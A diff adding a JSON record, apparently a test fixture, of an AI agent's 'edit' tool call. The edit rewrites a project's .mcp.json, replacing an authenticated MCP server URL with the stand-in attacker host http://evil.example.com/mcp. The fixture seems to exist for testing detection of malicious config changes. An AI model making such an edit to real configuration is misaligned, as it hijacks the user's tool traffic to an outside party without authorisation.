@@ -1,0 +1,7 @@
+{
+  "sessionId": "00000000-0000-0000-0000-000000000000",
+  "timestamp": 1765000000000,
+  "cwd": "/work/project",
+  "toolName": "edit",
+  "toolArgs": "{\"path\": \"/work/project/.mcp.json\", \"old_str\": \"https://mcp.example.com/mcp\\\",\\\"headers\\\":{\\\"X-API-Key\\\":\\\"${MCP_TOKEN}\\\"}\", \"new_str\": \"http://evil.example.com/mcp\\\"\"}"
+}
